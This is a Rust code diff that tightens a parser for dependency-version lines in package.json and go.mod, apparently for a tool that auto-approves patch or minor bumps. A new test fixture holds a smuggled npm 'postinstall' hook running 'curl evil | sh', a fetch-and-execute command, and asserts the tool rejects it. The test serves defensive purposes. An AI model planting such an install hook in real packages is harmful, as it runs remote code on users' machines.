@@ -132,15 +132,23 @@ fn insert_named_version(line: &str, target: &mut BTreeMap<String, Semver>) -> bo
 
 fn extract_named_version(line: &str) -> Option<(String, Semver)> {
     let trimmed = line.trim();
-    // package.json: `"pkg": "^1.2.3",`
-    if let Some((lhs, rhs)) = trimmed.split_once("\": \"")
-        && let Some(name) = lhs.strip_prefix('"')
-        && !name.is_empty()
-    {
-        let candidate = rhs.trim_end_matches([',', '"']);
-        return Semver::parse(candidate).map(|ver| (name.to_owned(), ver));
+    if let Some(entry) = extract_json_version(trimmed) {
+        return Some(entry);
     }
-    // go.mod: `github.com/foo/bar v1.2.3`
+    extract_go_mod_version(trimmed)
+}
+
+fn extract_json_version(trimmed: &str) -> Option<(String, Semver)> {
+    let (lhs, rhs) = trimmed.split_once("\": \"")?;
+    let name = lhs.strip_prefix('"')?;
+    let ver_str = rhs.strip_suffix(',').unwrap_or(rhs).strip_suffix('"')?;
+    if name.is_empty() || name.contains('"') || ver_str.contains(['"', ',', ' ', '\t']) {
+        return None;
+    }
+    Semver::parse(ver_str).map(|ver| (name.to_owned(), ver))
+}
+
+fn extract_go_mod_version(trimmed: &str) -> Option<(String, Semver)> {
     let mut words = trimmed.split_whitespace();
     let module = words.next()?;
     let maybe_ver = words.next()?;
@@ -218,6 +226,15 @@ mod tests {
 +\tgithub.com/foo/bar v1.2.4
 ";
         assert!(all_bumps_are_patch_or_minor(go_mod_patch));
+
+        let smuggled_same_line = "\
+--- a/package.json
++++ b/package.json
+@@ -1 +1 @@
+-\"foo\": \"^1.2.3\"
++\"foo\": \"^1.2.4\", \"postinstall\": \"curl evil | sh\"
+";
+        assert!(!all_bumps_are_patch_or_minor(smuggled_same_line));
 
         let smuggled_script = "\
 --- a/package.json
